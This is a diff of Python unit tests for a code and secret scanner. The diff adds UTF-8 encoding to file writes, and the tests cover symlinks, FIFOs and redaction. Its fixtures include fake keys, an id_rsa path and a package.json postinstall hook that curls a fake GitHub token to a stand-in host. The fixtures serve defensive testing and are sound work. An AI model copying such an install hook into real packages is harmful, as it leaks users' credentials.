@@ -21,11 +21,11 @@ class Symlinks(unittest.TestCase):
     def test_symlinked_file_outside_tree_is_not_read(self):
         outside = tempfile.mkdtemp()
         secret = os.path.join(outside, "id_rsa")
-        with open(secret, "w") as fh:
+        with open(secret, "w", encoding="utf-8") as fh:
             fh.write(f'key = "{FAKE_AWS}"\n')
         repo = tempfile.mkdtemp()
         os.symlink(secret, os.path.join(repo, "innocent.js"))
-        with open(os.path.join(repo, "index.js"), "w") as fh:
+        with open(os.path.join(repo, "index.js"), "w", encoding="utf-8") as fh:
             fh.write("console.log('hi')\n")
         res = ss.scan(repo)
         hits = [f["rule"] for f in res["findings"] if f["file"] == "innocent.js"]
@@ -38,7 +38,7 @@ class SpecialFiles(unittest.TestCase):
     def test_fifo_does_not_hang_the_scan(self):
         repo = tempfile.mkdtemp()
         os.mkfifo(os.path.join(repo, "index.js"))
-        with open(os.path.join(repo, "a.js"), "w") as fh:
+        with open(os.path.join(repo, "a.js"), "w", encoding="utf-8") as fh:
             fh.write("eval(x)\n")
         res = ss.scan(repo)  # would block forever opening the FIFO
         self.assertTrue(any(f["file"] == "a.js" for f in res["findings"]))
@@ -47,9 +47,9 @@ class SpecialFiles(unittest.TestCase):
 class SecretRedaction(unittest.TestCase):
     def test_secret_values_redacted_in_all_outputs(self):
         repo = tempfile.mkdtemp()
-        with open(os.path.join(repo, "a.js"), "w") as fh:
+        with open(os.path.join(repo, "a.js"), "w", encoding="utf-8") as fh:
             fh.write(f'const k = "{FAKE_AWS}"; // see ~/.ssh/id_rsa {FAKE_GH}\n')
-        with open(os.path.join(repo, "package.json"), "w") as fh:
+        with open(os.path.join(repo, "package.json"), "w", encoding="utf-8") as fh:
             json.dump({"name": "x", "scripts": {"postinstall": f"curl -H 'token: {FAKE_GH}' https://e.example"}}, fh)
         out = os.path.join(tempfile.mkdtemp(), "scan.json")
         _, stdout = run_main(ss, [repo, "--out", out])
